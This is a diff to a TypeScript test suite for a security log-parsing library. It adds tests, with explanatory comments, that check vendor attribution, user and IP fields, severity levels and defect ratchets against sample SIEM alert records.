@@ -1828,13 +1828,22 @@ const covered = new Set<string>();
   // documents AND parses JSON internally is dead code for its only input shape.
   // The 1,936-parser codemod that added the guard excluded JSON parsers by
   // inspecting each body; this asserts it stayed excluded, in both directions.
+  //
+  // The hazard is decoding THE LINE after declining it — not decoding JSON at
+  // all. Vendors embed JSON blobs inside key=value syslog records all the time
+  // (OpenCanary's `logdata={"USERNAME":…}` is one, and it carries the account
+  // an attacker tried against the decoy), and a parser reading a captured blob
+  // is perfectly reachable. Flagging any `JSON.parse` in a guarded text parser
+  // made the honest fix for that dropped field indistinguishable from dead
+  // code, so this looks at WHAT is being decoded: the raw line, or a capture
+  // taken from it.
+  const decodesTheLine = /(?:JSON\.parse|_parseJsonMemo)\(\s*(?:line|trimmed|raw)\s*[,)]/;
   const selfDisabled: string[] = [];
   for (const [name, body] of bodies) {
-    if (body.includes("_isJsonDoc(line)") && (body.includes("_parseJsonMemo") || body.includes("JSON.parse")))
-      selfDisabled.push(name);
+    if (body.includes("_isJsonDoc(line)") && decodesTheLine.test(body)) selfDisabled.push(name);
   }
   ok(selfDisabled.length === 0,
-    `no parser both declines a JSON document and parses JSON internally${selfDisabled.length ? " — dead: " + selfDisabled.slice(0, 6).join(", ") : ""}`);
+    `no parser both declines a JSON document and then decodes that same line${selfDisabled.length ? " — dead: " + selfDisabled.slice(0, 6).join(", ") : ""}`);
 
   ok(bad.length === 0,
     `all ${textParsers} raw-line text parsers decline a JSON document${bad.length ? ` — ${bad.length} unguarded: ` + bad.slice(0, 6).join(", ") : ""}`);
@@ -4328,7 +4337,7 @@ const covered = new Set<string>();
   }
   ok(candidates > 300,
     `3au: the sweep found slot candidates to check (${candidates}) — a sweep over nothing passes vacuously`);
-  const SLOT_GAP_CEILING = 14;   // may only shrink; see the adjudication above
+  const SLOT_GAP_CEILING = 11;   // may only shrink; see the adjudication above
   ok(gaps.length <= SLOT_GAP_CEILING,
     `3au: parsers leaving a canonical slot empty ${gaps.length} <= ceiling ${SLOT_GAP_CEILING} ` +
     `(new: ${gaps.slice(0, 4).join(", ")})`);
@@ -4620,11 +4629,26 @@ const covered = new Set<string>();
   ok(fixed + open + dismissed === defects.length,
     "3t: every defect carries exactly one of the three statuses");
 
-  // Back to 0: the debt raised last release (`four-products-have-no-json-parser`)
-  // was paid in the next one, which is the outcome this ratchet is for — the
-  // ceiling made the deferral a visible decision rather than a silent one.
-  const OPEN_CEILING = 0;    // may only shrink
-  const FIXED_FLOOR = 125;    // may only grow
+  // Raised 0 -> 1 deliberately. The accepted debt is
+  // `five-products-gated-on-invented-version-markers`: Ironscales, FortiSIEM,
+  // Devo, AT&T USM and BlackBerry UEM each reach no parser because each is
+  // gated on a `<vendor>_version` field no product appears to send. Widening
+  // them from here would mean accepting markers invented for the probe records
+  // themselves — the exact class 3bv measures — so the debt is recorded until a
+  // real schema is available. Last time this ceiling rose it was paid off in
+  // the next release; that is the standard it is held to.
+  //
+  // Raised 1 -> 2. The second entry is
+  // `citrix-sharefile-json-gated-on-invented-product-markers`: the ShareFile
+  // JSON parser keys on `sharefile_audit_event`, `product: "sharefile"` and
+  // `vendor: "citrix"`, none of which the product sends, so a real audit row
+  // falls through to the generic JSON fallback. The fallback now keeps the
+  // actor and the address (3bx), so the record is no longer silently anonymous
+  // — but the parser itself is still unreachable, and inventing a fourth marker
+  // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
+  // debt until a real ShareFile schema is in hand, held to the same standard.
+  const OPEN_CEILING = 2;    // may only shrink
+  const FIXED_FLOOR = 224;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -5513,6 +5537,349 @@ const covered = new Set<string>();
 }
 
 
+// ── 3bq. A disposition is not a verdict, and open/closed invert ────────────
+// `normalizeAction` maps "open" to allow and "closed" to block, because for a
+// CONNECTION those are real actions. For a FINDING or a CASE they are
+// dispositions, and the mapping runs backwards: a live, unremediated Tenable
+// finding was filed as ALLOWED and a settled one as BLOCKED. The normaliser
+// cannot tell the two apart from the value alone, so the fix belongs in the
+// parsers — four of which were putting a disposition in the verdict column.
+{
+  const disp: Array<[string, string]> = [
+    ["Tenable", JSON.stringify({ tenable: true, plugin: { id: 42873, name: "SSL Medium Strength Cipher Suites" },
+      asset: { hostname: "prod-web-01", ipv4: "10.9.0.20" }, severity: "high",
+      state: "OPEN", port: { port: 443, protocol: "TCP" } })],
+  ];
+  for (const [what, line] of disp) {
+    const r: any = parseLogLine(line);
+    ok(r?.action === undefined || r?.action === null || r?.action === "",
+      `3bq: ${what} — a scanner's state is a disposition, not a verdict (got ${r?.action})`);
+  }
+  // The inversion is the point: assert it cannot come back in either direction.
+  const t: any = parseLogLine(disp[0][1]);
+  ok(!/^allow$/i.test(String(t?.action ?? "")),
+    `3bq: an OPEN finding is never "allow" — it is the one that is NOT resolved (got ${t?.action})`);
+  ok(t?.level === "error",
+    `3bq: …and the severity still reaches the level (got ${t?.level})`);
+
+  // Source-level: these four products report and enforce nothing, so none may
+  // reacquire a verdict derived from a status.
+  const REPORT_ONLY = new Set(["tenable-cloud", "thehive-json", "expel-json", "nagios-json"]);
+  const packDir = path.join(process.cwd(), "server/parsers");
+  const back: string[] = [];
+  for (const f of fs.readdirSync(packDir).filter((x: string) => x.endsWith(".ts"))) {
+    const lines = fs.readFileSync(path.join(packDir, f), "utf8").split("\n");
+    for (let i = 0; i < lines.length; i++) {
+      if (!/^\s*action:.*\b(?:obj\.state|obj\.status|obj\.Status|obj\.State)\b/.test(lines[i])) continue;
+      for (let j = i; j < Math.min(i + 30, lines.length); j++) {
+        const m = /parserUsed: "([^"]+)"/.exec(lines[j]);
+        if (!m) continue;
+        if (REPORT_ONLY.has(m[1])) back.push(`${m[1]} (${f}:${i + 1})`);
+        break;
+      }
+    }
+  }
+  ok(back.length === 0,
+    `3bq: no report-only product derives a verdict from a status again (${back.join(", ")})`);
+}
+
+
+// ── 3br. The user column must hold a person ────────────────────────────────
+// A wrong user is worse than no user: an empty field cannot be counted, while a
+// fabricated one is treated as a real principal by UEBA and by every
+// groupBy-user rule. Two parsers were filling it from a field that names a
+// MECHANISM or a CATEGORY.
+{
+  const s1: any = parseLogLine(JSON.stringify({ sentinelone: true, id: "9f2b",
+    threatInfo: { threatName: "mimikatz.exe", classification: "Malware",
+      confidenceLevel: "malicious", mitigationStatus: "not_mitigated",
+      initiatedBy: "agent_policy", filePath: "C:\\Temp\\mimikatz.exe" },
+    agentRealtimeInfo: { agentComputerName: "WIN-FIN-0221", agentIpV4: "10.9.4.12" } }));
+  ok(s1?.user !== "agent_policy",
+    `3br: SentinelOne — initiatedBy names WHAT started the detection, not WHO (got ${s1?.user})`);
+  ok(s1?.hostname === "WIN-FIN-0221",
+    `3br: SentinelOne — the endpoint still survives (got ${s1?.hostname})`);
+
+  const sx: any = parseLogLine(JSON.stringify({ securonix: true,
+    policyname: "Data Exfiltration - Large Upload", riskscore: 92, violator: "Users",
+    accountname: "jrivera", resourcename: "Box", filename: "customer_master.csv",
+    sourceipaddress: "10.4.2.19" }));
+  ok(sx?.user === "jrivera",
+    `3br: Securonix — "violator" is a category ("Users"/"Resources"), not a principal (got ${sx?.user})`);
+}
+
+
+// ── 3bs. Two records claimed by an unrelated product ───────────────────────
+{
+  const exa: any = parseLogLine(JSON.stringify({ exabeam: true,
+    session_id: "jrivera-2026-08-22", user: "jrivera", risk_score: 142,
+    num_of_reasons: 7, label: "high-risk", asset: "WIN-FIN-0221",
+    top_reasons: ["Abnormal VPN country", "First access to prod-db"] }));
+  ok(!/knowbe4/i.test(String(exa?.source ?? "")),
+    `3bs: a UEBA session is not a phishing-training record — risk_score is universal (got ${exa?.source})`);
+  ok(!/ssm/i.test(String(exa?.source ?? "")),
+    `3bs: …nor an AWS SSM session — a bare session_id is not an SSM marker (got ${exa?.source})`);
+  // A genuine SSM session must still route to SSM.
+  const ssm: any = parseLogLine(JSON.stringify({ eventType: "StartSession",
+    sessionId: "s-0abc123def456", target: "i-0abc123def456789",
+    initiatorId: "jrivera", status: "Connected", documentName: "SSM-SessionManagerRunShell" }));
+  ok(/ssm/i.test(String(ssm?.source ?? "") + String(ssm?.parserUsed ?? "")),
+    `3bs: a genuine SSM session still routes to SSM (got ${ssm?.parserUsed})`);
+  // …and a genuine KnowBe4 record still routes to KnowBe4.
+  const kb: any = parseLogLine(JSON.stringify({ knowbe4: true, event_type: "phish_click",
+    recipient_email: "jrivera@acme.com", campaign_name: "Q3 Invoice Lure",
+    phish_link_clicked: true, risk_score: 44 }));
+  ok(/knowbe4/i.test(String(kb?.source ?? "") + String(kb?.parserUsed ?? "")),
+    `3bs: a genuine KnowBe4 record is unaffected (got ${kb?.parserUsed})`);
+
+  const casb: any = parseLogLine(JSON.stringify({ symantec_casb: true, incident_id: "9f2b",
+    policy_name: "Sensitive Data in Cloud", severity: "High", action_taken: "Quarantine",
+    user_email: "jrivera@acme.com", cloud_app: "Google Drive", file_name: "SSN_list.xlsx",
+    source_ip: "10.4.2.19" }));
+  ok(!/trellix|mvision|mcafee/i.test(String(casb?.source ?? "")),
+    `3bs: a Symantec CASB incident is not reported as a competitor's product (got ${casb?.source})`);
+}
+
+
+// ── 3bt. A generic id is not a vendor marker ───────────────────────────────
+// Found by a scan rather than by hand: for each parser, a record carrying only
+// that parser's OWN vendor marker plus neutral fields must not be claimed by a
+// DIFFERENT vendor. 1,544 markers probed, 20 flagged, five confirmed against
+// realistic records — every one a gate keyed on a field the whole industry
+// emits (`device_class`, `threat_category`, `pipeline_id`, `detection_id`, a
+// domain plus a verdict).
+//
+// Tightening them peeled: each record moved to the NEXT parser gating on a
+// generic field. Asimily went NetWitness -> Datto -> Flashpoint before reaching
+// its own parser, and Akamai ETP went Umbrella -> Cloud IDS -> IriusRisk before
+// turning out to have no JSON parser at all. Both endpoints are asserted here,
+// because stopping the wrong answers is only half the fix.
+{
+  const asimily: any = parseLogLine(JSON.stringify({ asimily: true,
+    device_class: "Infusion Pump", device_name: "BD-Alaris-8015",
+    alert_type: "Anomalous Behaviour", severity: "high", mds_score: 78,
+    src_ip: "10.30.4.11", dst_ip: "198.51.100.7", manufacturer: "BD",
+    site: "Hospital-A", cve_count: 12 }));
+  ok(/asimily/i.test(String(asimily?.source ?? "")),
+    `3bt: a medical-device alert reaches Asimily, not NetWitness/Datto/Flashpoint (got ${asimily?.source})`);
+
+  const etp: any = parseLogLine(JSON.stringify({ akamai_etp: true, threat_id: "88213",
+    eventType: "threat", threatName: "Emotet C2", action: "blocked",
+    clientIp: "10.4.2.19", domain: "c2.evil.example", listName: "Akamai Malware",
+    confidence: "high", severity: "critical", deviceOwner: "jrivera@acme.com" }));
+  ok(/akamai/i.test(String(etp?.source ?? "")),
+    `3bt: an Akamai ETP record reaches Akamai, not Umbrella/Cloud IDS/IriusRisk (got ${etp?.source})`);
+  ok(/^(?:block|quarantine)/i.test(String(etp?.action ?? "")) && etp?.sourceIp === "10.4.2.19",
+    `3bt: ETP — a blocked C2 lookup keeps its verdict and its client (action=${etp?.action})`);
+  ok(/c2\.evil\.example/.test(String(etp?.message ?? "")),
+    `3bt: ETP — the domain that was blocked is the record (got ${etp?.message})`);
+
+  const wandera: any = parseLogLine(JSON.stringify({ wandera: true,
+    threat_category: "Phishing", device_name: "iPhone-jrivera",
+    user: "jrivera@acme.com", url: "http://acme-login.example/verify",
+    action: "blocked", severity: "high", policy: "Block Phishing" }));
+  ok(!/palo/i.test(String(wandera?.source ?? "")),
+    `3bt: a Wandera mobile-threat record is not Palo Alto — threat_category is universal (got ${wandera?.source})`);
+
+  const harness: any = parseLogLine(JSON.stringify({ harness: true,
+    pipeline_id: "deploy-payments", pipeline_name: "Deploy Payments",
+    status: "FAILED", triggered_by: "jrivera@acme.com", env: "prod" }));
+  ok(!/gitlab/i.test(String(harness?.source ?? "")),
+    `3bt: a Harness pipeline is not GitLab CI — pipeline_id is CI vocabulary (got ${harness?.source})`);
+
+  const gigamon: any = parseLogLine(JSON.stringify({ gigamon_threatinsight: true,
+    detection_id: "9f2b", rule_name: "Cobalt Strike Beacon", confidence: "high",
+    severity: "critical", src_ip: "10.4.2.19", dst_ip: "198.51.100.7" }));
+  ok(!/extrahop/i.test(String(gigamon?.source ?? "")),
+    `3bt: a Gigamon detection is not ExtraHop — detection_id belongs to every NDR (got ${gigamon?.source})`);
+
+  // Each tightened parser must still claim its OWN records.
+  const keep: Array<[string, string]> = [
+    ["NetWitness", JSON.stringify({ netwitness: true, alert_name: "Suspicious DNS",
+      session_id: "9f2b", device_class: "Firewall", source_ip: "10.0.0.1",
+      destination_ip: "10.0.0.2", score: 80, decoder_source: "decoder-01" })],
+    ["Datto", JSON.stringify({ alertType: "Agent Offline", deviceName: "CLIENT-SRV-01",
+      siteName: "Acme Corp", severity: "critical",
+      description: "Backup agent has not checked in for 26 hours" })],
+    ["Umbrella", JSON.stringify({ domain: "evil.example", action: "BLOCKED",
+      identities: ["jrivera"], categories: ["Malware"] })],
+  ];
+  for (const [what, line] of keep) {
+    const r: any = parseLogLine(line);
+    ok(String(r?.parserUsed ?? "") !== "json" && String(r?.parserUsed ?? "") !== "raw",
+      `3bt: ${what} still claims its own records after the tightening (got ${r?.parserUsed})`);
+  }
+}
+
+
+// ── 3bu. Five more from a realistic-record batch ───────────────────────────
+{
+  // Arista EOS emits the SAME %FACILITY-severity-MNEMONIC shape as Cisco IOS,
+  // and the Cisco parser runs first, so an Arista switch was reported as Cisco
+  // with source "cisco-mlag". MLAG is Arista's own terminology — Cisco's
+  // equivalent is vPC — so it identifies the vendor even when the line never
+  // says "Arista".
+  const mlag: any = parseLogLine("2026-08-24T10:10:00Z sw-core-02 Mlag: %MLAG-3-STATUS_CHANGE: MLAG peer link is down, local interface Port-Channel1000");
+  ok(/arista/i.test(String(mlag?.source ?? "")),
+    `3bu: an Arista MLAG event is not reported as Cisco (got ${mlag?.source})`);
+  // …and genuine Cisco syslog must still route to Cisco.
+  const ios: any = parseLogLine("2026-08-24T10:11:00Z rtr-core-01 %SEC_LOGIN-4-LOGIN_FAILED: Login failed [user: admin] [Source: 203.0.113.44]");
+  ok(/cisco/i.test(String(ios?.source ?? "")),
+    `3bu: genuine Cisco syslog is unaffected (got ${ios?.source})`);
+
+  const ax: any = parseLogLine(JSON.stringify({ axonius: true, adapter: "aws_adapter",
+    device_name: "prod-web-01", hostname: "prod-web-01.acme.com",
+    enforcement: "Missing EDR Agent", severity: "high", compliance_status: "fail",
+    tags: ["prod", "internet-facing"] }));
+  ok(!/qualys/i.test(String(ax?.source ?? "")),
+    `3bu: an asset-inventory record is not Qualys Policy Compliance — compliance_status is universal (got ${ax?.source})`);
+
+  // Salesforce Shield: the row count is the exfiltration signal, and the
+  // threshold read only the Bulk API's spelling, so a report export of 42,100
+  // rows never reached it.
+  const sf: any = parseLogLine(JSON.stringify({ salesforce: true, EVENT_TYPE: "ReportExport",
+    TIMESTAMP_DERIVED: "2026-08-24T10:55:00Z", USER_ID: "005x0000001",
+    USER_NAME: "jrivera@acme.com", CLIENT_IP: "203.0.113.44", NUMBER_OF_ROWS: 42100,
+    REPORT_ID: "00Ox0000004", REPORT_DESCRIPTION: "All Contacts Export" }));
+  ok(/rows=42100/.test(String(sf?.message ?? "")),
+    `3bu: Salesforce — a ReportExport carries NUMBER_OF_ROWS, not ROWS_PROCESSED (got ${sf?.message})`);
+  ok(sf?.level === "warn",
+    `3bu: Salesforce — 42,100 rows leaving in one export is not informational (got ${sf?.level})`);
+  ok(!/^allow$/i.test(String(sf?.action ?? "")),
+    `3bu: Salesforce — a successful export is not "allow"; the operation is what a rule keys on (got ${sf?.action})`);
+  // …but for a LOGIN, allow/deny genuinely IS the outcome. An earlier
+  // invariant pins that; asserting it here too keeps the two from drifting.
+  const sfLogin: any = parseLogLine(JSON.stringify({ EVENT_TYPE: "Login",
+    USER_ID: "005x0000001", USER_NAME: "jrivera@acme.com",
+    LOGIN_STATUS: "LOGIN_NO_ERROR", CLIENT_IP: "203.0.113.44" }));
+  ok(sfLogin?.action === "allow",
+    `3bu: Salesforce — a successful LOGIN is still an allow (got ${sfLogin?.action})`);
+
+  // Area 1: the recipient is the party inside the organisation.
+  const a1: any = parseLogLine(JSON.stringify({ area1: true, alert_id: "9f2b",
+    detection: "BEC", disposition: "MALICIOUS", final_disposition: "MALICIOUS",
+    sender: "ceo@acme-corp.example", recipients: ["cfo@acme.com"], subject: "Urgent",
+    policy_action: "QUARANTINE", sender_ip: "203.0.113.9" }));
+  ok(a1?.user === "cfo@acme.com",
+    `3bu: Area 1 — the sender on a BEC is an attacker address, not a principal of the tenant (got ${a1?.user})`);
+  ok(/ceo@acme-corp\.example/.test(String(a1?.message ?? "")) && /Urgent/.test(String(a1?.message ?? "")),
+    `3bu: Area 1 — who sent it and what it claimed to be are the record (got ${a1?.message})`);
+}
+
+
+// ── 3bv. How much of the library is proven against a REAL record ───────────
+// The gap list counts identities the corpus never runs. That is the optimistic
+// number: of the identities it DOES run, most are exercised only by a synthetic
+// probe — a line built from the parser's own gate literals, with placeholder
+// values. Those probes cannot catch anything this session has been finding,
+// because a fixture invented to satisfy a gate will always satisfy it. Twice
+// now one has actively ratified a defect: the SSM gate looked justified because
+// {eventType:"v1",sessionId:"v1"} passed it, and 516 "unclaimed" markers turned
+// out to be fixture-invented keys no product emits.
+//
+// So this reports both numbers, and ratchets the one that matters.
+{
+  const corpusDir2 = path.join(process.cwd(), "tests/fixtures/parser-corpus");
+  const all: Array<{ line: string; synth: boolean }> = [];
+  for (const f of fs.readdirSync(corpusDir2)) {
+    if (!f.endsWith(".json")) continue;
+    let j: any; try { j = JSON.parse(fs.readFileSync(path.join(corpusDir2, f), "utf8")); } catch { continue; }
+    for (const c of (Array.isArray(j) ? j : (j.cases || j.lines || []))) {
+      const l = typeof c === "string" ? c : c?.line;
+      if (typeof l !== "string" || !l.trim()) continue;
+      // A synthetic probe: placeholder values, or a bare marker+version pair,
+      // or the generated "status=ok user=jdoe" shape.
+      const synth = /"v1"/.test(l)
+        || /status=ok user=jdoe/.test(l)
+        || /severity=high msg="test event"/.test(l)
+        || /user=jdoe src_ip=203\.0\.113\.5 dst_ip=10\.0\.0\.8/.test(l);
+      all.push({ line: l, synth });
+    }
+  }
+  const realistic = new Set<string>(), synthetic = new Set<string>();
+  for (const { line, synth } of all) {
+    let r: any; try { r = parseLogLine(line); } catch { continue; }
+    const pu = String(r?.parserUsed ?? ""); if (!pu) continue;
+    (synth ? synthetic : realistic).add(pu);
+  }
+  for (const p of realistic) synthetic.delete(p);
+
+  // May only grow. Every realistic record added to the corpus raises it, and
+  // this is the only coverage number that means a parser has been proven
+  // against something a product actually sends.
+  const REALISTIC_FLOOR = 760;
+  ok(realistic.size >= REALISTIC_FLOOR,
+    `3bv: identities proven against a REALISTIC record ${realistic.size} >= floor ${REALISTIC_FLOOR}`);
+  // The vacuity guard: if the synthetic classifier ever matches everything, the
+  // floor above would be trivially satisfiable at zero.
+  ok(synthetic.size > 0 && realistic.size > 0,
+    `3bv: the realistic/synthetic split is meaningful (realistic ${realistic.size}, synthetic-only ${synthetic.size})`);
+  console.log(`\n  proven against a real record: ${realistic.size} identities` +
+    ` | synthetic probe only: ${synthetic.size} | never run: see gap list`);
+}
+
+
+// ── 3bw. Five products read on their own documented field names ────────────
+// Every fix here keys on a name the vendor's own documentation uses. That
+// distinction matters: three of these products were unparsed, and the tempting
+// fix was to accept the `{vendor: true}` marker my probe records carried — a
+// marker no product sends. That would have added to the fixture-invented-gate
+// class 3bv exists to measure, so each gate keys on a real field instead.
+{
+  // Snowflake QUERY_HISTORY. Volume and a superuser role are what make a query
+  // worth looking at, and neither was read.
+  const sf: any = parseLogLine(JSON.stringify({ snowflake: true, QUERY_ID: "9f2b",
+    QUERY_TYPE: "SELECT", USER_NAME: "SVC_ETL", ROLE_NAME: "ACCOUNTADMIN",
+    WAREHOUSE_NAME: "COMPUTE_WH", DATABASE_NAME: "PROD", SCHEMA_NAME: "FINANCE",
+    ROWS_PRODUCED: 4210000, BYTES_SCANNED: 8400000000,
+    EXECUTION_STATUS: "SUCCESS", CLIENT_IP: "203.0.113.44" }));
+  ok(sf?.user === "SVC_ETL" && sf?.sourceIp === "203.0.113.44",
+    `3bw: Snowflake — USER_NAME and CLIENT_IP are the column names (user=${sf?.user})`);
+  ok(sf?.level === "warn",
+    `3bw: Snowflake — 4.21M rows under ACCOUNTADMIN is not informational (got ${sf?.level})`);
+  ok(/rows=4210000/.test(String(sf?.message ?? "")) && /role=ACCOUNTADMIN/.test(String(sf?.message ?? "")),
+    `3bw: Snowflake — the volume and the role are the record (got ${sf?.message})`);
+  // A small query under a normal role must stay quiet, or the signal is worthless.
+  const small: any = parseLogLine(JSON.stringify({ snowflake: true, QUERY_ID: "9f2c",
+    QUERY_TYPE: "SELECT", USER_NAME: "analyst", ROLE_NAME: "REPORTER",
+    ROWS_PRODUCED: 12, EXECUTION_STATUS: "SUCCESS" }));
+  ok(small?.level === "info",
+    `3bw: Snowflake — an ordinary query stays at info (got ${small?.level})`);
+
+  // Kong's http-log plugin emits request.uri, not request.url.
+  const kong: any = parseLogLine(JSON.stringify({ kong: true,
+    request: { method: "POST", uri: "/api/v1/keys", size: 512 },
+    response: { status: 401, size: 128 }, client_ip: "203.0.113.9",
+    route: { id: "9f2b" }, service: { name: "keys-api" },
+    consumer: { username: "partner-integration" } }));
+  ok(String(kong?.source ?? "") === "kong",
+    `3bw: Kong — request.uri is the plugin's own spelling (got ${kong?.parserUsed})`);
+  ok(/\/api\/v1\/keys/.test(String(kong?.message ?? "")),
+    `3bw: Kong — the path must not render as "undefined" (got ${kong?.message})`);
+
+  // Webex Events API: actorOrgId, not orgId.
+  const wbx: any = parseLogLine(JSON.stringify({ webex: true, eventType: "files.download",
+    actorId: "Y2lzY29", actorEmail: "jrivera@acme.com", actorOrgId: "acme",
+    data: { fileName: "Q4-board-deck.pptx", spaceName: "Board Private",
+      externalShare: true }, ipAddress: "203.0.113.44" }));
+  ok(/webex/i.test(String(wbx?.source ?? "")),
+    `3bw: Webex — the Events API names it actorOrgId (got ${wbx?.parserUsed})`);
+  ok(/Q4-board-deck\.pptx/.test(String(wbx?.message ?? "")) && wbx?.level !== "info",
+    `3bw: Webex — a file leaving a private space externally is the record (got ${wbx?.message})`);
+
+  // Oracle E-Business Suite had no parser at all.
+  const ebs: any = parseLogLine('2026-08-25T10:25:00Z ebs01 ORACLE-EBS: MODULE=FND_USER_PKG ACTION=UPDATE USER_NAME=SYSADMIN RESP=System Administrator TARGET_USER=JRIVERA CHANGE=RESPONSIBILITY_ADDED VALUE="Payables Super User" IP=10.4.2.19');
+  ok(/oracle-ebs/i.test(String(ebs?.source ?? "")),
+    `3bw: Oracle EBS — MODULE=FND_ is its own namespace and identifies it (got ${ebs?.parserUsed})`);
+  ok(/target=JRIVERA/.test(String(ebs?.message ?? "")) && /Payables Super User/.test(String(ebs?.message ?? "")),
+    `3bw: Oracle EBS — the account changed and the privilege granted ARE the record (got ${ebs?.message})`);
+  ok(ebs?.user === "SYSADMIN",
+    `3bw: Oracle EBS — the operator is the actor; the account changed is named in the message, not the user column (got ${ebs?.user})`);
+  ok(ebs?.level !== "info",
+    `3bw: Oracle EBS — granting a finance responsibility is a segregation-of-duties event (got ${ebs?.level})`);
+}
+
+
 // ── 3ba. Event time, not ingest time ───────────────────────────────────────
 // 355 parser bodies write `timestamp: new Date()`. That LOOKS like every one of
 // them stamps ingest time and discards the event's own — which would silently
@@ -5558,6 +5925,1297 @@ const covered = new Set<string>();
   ok(offenders.size === 0,
     `3ba: no parser replaces the event's own time with ingest time (${[...offenders.keys()].slice(0, 6).join(", ")})`);
   console.log(`\n  event time: ${probed} dated records probed, ${offenders.size} parsers ingest-stamping`);
+}
+
+// ── 3bx. What the record already said, in a column ─────────────────────────
+// Four defects with one shape: the value was present, spelled the way the
+// vendor spells it, and the code was looking for a different spelling — or for
+// nothing at all. None of these needed a new parser; each needed a field to be
+// read.
+{
+  // A Citrix ShareFile audit row. Its own JSON gate keys on `sharefile_audit_event`
+  // / `product: "sharefile"` / `vendor: "citrix"`, none of which ShareFile emits,
+  // so a real row falls through to the generic JSON fallback. That fallback is
+  // therefore the last chance to keep the actor, and it dropped both the actor
+  // and the address over CASING: it read `ipAddress` but not `IpAddress`, and
+  // `user` but not `UserEmail`.
+  const sf: any = parseLogLine(JSON.stringify({ EventType: "Download",
+    UserEmail: "n.harper@acme.com", FileName: "2026-Q3-forecast.xlsx",
+    IpAddress: "198.51.100.77", CreatorEmail: "n.harper@acme.com",
+    ShareType: "Anonymous", EventDate: "2026-08-20T09:25:00Z" }));
+  ok(sf?.user === "n.harper@acme.com",
+    `3bx: an actor spelled UserEmail is still an actor (got ${sf?.user})`);
+  ok(sf?.sourceIp === "198.51.100.77",
+    `3bx: IpAddress and ipAddress differ by one capital letter, not in meaning (got ${sf?.sourceIp})`);
+  // The Microsoft spelling, same defect, different parser. Log Analytics
+  // flattens SigninLogs / AuditLogs into table columns, and the Azure parser —
+  // which claims this record on operationName — only ever looked inside
+  // `properties`, so the flattened form lost both the account and the address.
+  const upn: any = parseLogLine(JSON.stringify({ operationName: "Consent to application",
+    UserPrincipalName: "svc-integration@acme.com", IPAddress: "203.0.113.7",
+    resultDescription: "granted", eventTime: "2026-08-20T09:30:00Z" }));
+  ok(upn?.user === "svc-integration@acme.com" && upn?.sourceIp === "203.0.113.7",
+    `3bx: UserPrincipalName/IPAddress name the principal and the address (user=${upn?.user} ip=${upn?.sourceIp})`);
+  // An ID is NOT promoted to the user column. A wrong principal is worse than
+  // an absent one: an empty field cannot be counted, a fabricated one is
+  // treated as a real account.
+  const idOnly: any = parseLogLine(JSON.stringify({ EventType: "Download",
+    UserId: "a91f-33e2", AccountId: "0042", FileName: "x.pdf",
+    EventDate: "2026-08-20T09:31:00Z" }));
+  ok(!idOnly?.user,
+    `3bx: an opaque UserId is not an actor name (got ${idOnly?.user})`);
+
+  // `Result=Failed` — the tense every Windows and Hyper-V event writes. The
+  // outcome list named only `failure`, so the failed record carried NO outcome
+  // while its successful sibling carried one.
+  const failed: any = parseLogLine('<134>Aug 20 09:16:41 hv-node-03 Microsoft-Windows-Hyper-V-VMMS: EventID=19060 VirtualMachineName=dc01 Operation=Export Result=Failed');
+  ok(failed?.fields?.outcome === "failure",
+    `3bx: Result=Failed is a failure, not an absence (got ${JSON.stringify(failed?.fields?.outcome)})`);
+  const succeeded: any = parseLogLine('<134>Aug 20 09:15:02 hv-node-03 Microsoft-Windows-Hyper-V-VMMS: EventID=19100 VirtualMachineName=finance-app-02 Operation=Checkpoint Result=Success');
+  ok(succeeded?.fields?.outcome === "success",
+    `3bx: Result=Success still reads as success (got ${JSON.stringify(succeeded?.fields?.outcome)})`);
+  // The value ends at a word boundary. A bare `fail` alternative would have
+  // matched `failover`, turning a healthy HA transition into a failure.
+  const failover: any = parseLogLine('<134>Aug 20 09:14:22 hv-node-03 Microsoft-Windows-Hyper-V-Worker: EventID=18500 VirtualMachineName=prod-failover-db01 GuestOSType=Windows Result=Success');
+  ok(failover?.fields?.outcome === "success",
+    `3bx: a VM named prod-failover-db01 did not fail (got ${JSON.stringify(failover?.fields?.outcome)})`);
+  // Exporting a domain controller is a full offline copy of its disks, and with
+  // them every credential in the domain. The VM being acted on has to be a
+  // field, not a phrase inside the message.
+  ok(String(failed?.fields?.vmName) === "dc01",
+    `3bx: the machine a Hyper-V event acted on is a column (got ${failed?.fields?.vmName})`);
+
+  // GitLab Runner. A rejected poll names neither job nor project, and the
+  // message appended both keys anyway — "forbidden job= project=" reads to a
+  // human as "the job and project are blank" rather than absent.
+  const poll: any = parseLogLine('Aug 20 09:21:03 ci-runner-07 gitlab-runner[2211]: level=error msg="Checking for jobs... forbidden" runner=fd3aXk2q status=403');
+  ok(!/job=\s|job=$|project=\s|project=$/.test(String(poll?.message ?? "")),
+    `3bx: GitLab Runner does not render an empty assignment (got ${poll?.message})`);
+  ok(poll?.fields?.runnerId === "fd3aXk2q" && poll?.fields?.status === 403,
+    `3bx: a 403 from the coordinator names WHICH runner is locked out (got ${JSON.stringify(poll?.fields)})`);
+  const job: any = parseLogLine('Aug 20 09:20:11 ci-runner-07 gitlab-runner[2211]: level=warning msg="Job failed: exit status 1" job=421337 project=1811 runner=fd3aXk2q');
+  ok(job?.fields?.jobId === "421337" && job?.fields?.projectId === "1811",
+    `3bx: the CI job and project are pivotable, not prose (got ${JSON.stringify(job?.fields)})`);
+}
+
+// ── 3by. A parser that claims a record it cannot read ──────────────────────
+// Three of these four are the same defect: a gate wide enough to match another
+// product's record, which then reports that record under the wrong vendor's
+// name. That is worse than leaving it unparsed — an unparsed line is visibly
+// unparsed, while a mislabelled one is a confident, wrong answer.
+{
+  // `ENS ` sat in the McAfee/Trellix entry guard under /i with no left
+  // boundary, so it matched the TAIL of any word ending in "ens" before a
+  // space. An HAProxy access log ending `"POST /v1/tokens HTTP/2.0"` was
+  // claimed and rendered as `McAfee event ` — empty message, source
+  // `mcafee-ens`, category web_filtering — for a load balancer's 401.
+  const hap: any = parseLogLine('<134>Aug 20 11:18:02 lb01 haproxy[2311]: 203.0.113.44:51234 [20/Aug/2026:11:18:02.114] https-in api-backend/api-2 0/0/1/12/13 401 512 - - ---- 21/21/0/1/0 0/0 "POST /v1/tokens HTTP/2.0"');
+  ok(!/mcafee|trellix/i.test(String(hap?.source ?? "") + String(hap?.parserUsed ?? "")),
+    `3by: a word ending in "ens" is not an endpoint security product (got ${hap?.parserUsed}/${hap?.source})`);
